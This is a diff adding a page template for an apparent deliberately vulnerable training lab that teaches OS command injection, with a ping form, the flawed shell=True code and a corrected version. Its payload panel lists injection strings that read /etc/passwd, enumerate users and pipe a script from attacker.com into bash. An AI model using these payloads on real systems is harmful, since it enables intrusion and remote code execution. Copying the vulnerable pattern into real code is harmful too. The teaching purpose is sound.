@@ -1,0 +1,67 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}Command Injection — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 11</div>
+  <h1>COMMAND INJECTION</h1>
+  <span class="vuln-badge">OS COMMAND INJECTION — A03</span>
+</div>
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">Network Diagnostic Tool — shell=True</span></div>
+    <div class="card-body">
+      <form method="POST" action="/cmd-injection">
+        <div class="form-group">
+          <label>HOST TO PING</label>
+          <input type="text" name="host" placeholder="Try: 127.0.0.1; whoami" value="{{ request.form.get('host','') }}">
+        </div>
+        <button type="submit" class="btn btn-red">RUN PING</button>
+      </form>
+      {% if cmd_used %}
+      <hr>
+      <label>COMMAND EXECUTED (server-side)</label>
+      <div class="code-block red">$ {{ cmd_used }}</div>
+      {% endif %}
+      {% if output %}
+      <label>OUTPUT</label>
+      <div class="code-block red" style="white-space:pre-wrap">{{ output }}</div>
+      {% endif %}
+      {% if error %}<div class="alert alert-amber">{{ error }}</div>{% endif %}
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">Injection Payloads</span></div>
+    <div class="card-body">
+      <h3>Unix/Linux</h3>
+      <div class="code-block red" style="font-size:.8rem">127.0.0.1; whoami
+127.0.0.1; id
+127.0.0.1; cat /etc/passwd
+127.0.0.1 | ls -la /
+127.0.0.1 && uname -a
+127.0.0.1 `id`
+$(id)
+127.0.0.1; curl http://attacker.com/shell.sh | bash</div>
+      <h3>Windows</h3>
+      <div class="code-block red" style="font-size:.8rem">127.0.0.1 & whoami
+127.0.0.1 & dir C:\
+127.0.0.1 | type C:\Windows\win.ini
+127.0.0.1 && net user</div>
+      <h3>Why It's Vulnerable</h3>
+      <div class="code-block red" style="font-size:.8rem">subprocess.run(
+  f"ping -c 1 {host}",  # ← user input in shell command
+  shell=True            # ← shell=True is the root cause
+)</div>
+      <h3>The Fix</h3>
+      <div class="code-block" style="font-size:.8rem">subprocess.run(
+  ["ping", "-c", "1", host],  # ← list form
+  shell=False,                 # ← no shell
+  timeout=5
+)
+# Also validate host format with regex:
+import re
+if not re.match(r'^[\w.\-]{1,253}$', host):
+    return "Invalid host"</div>
+    </div>
+  </div>
+</div>
+{% endblock %}
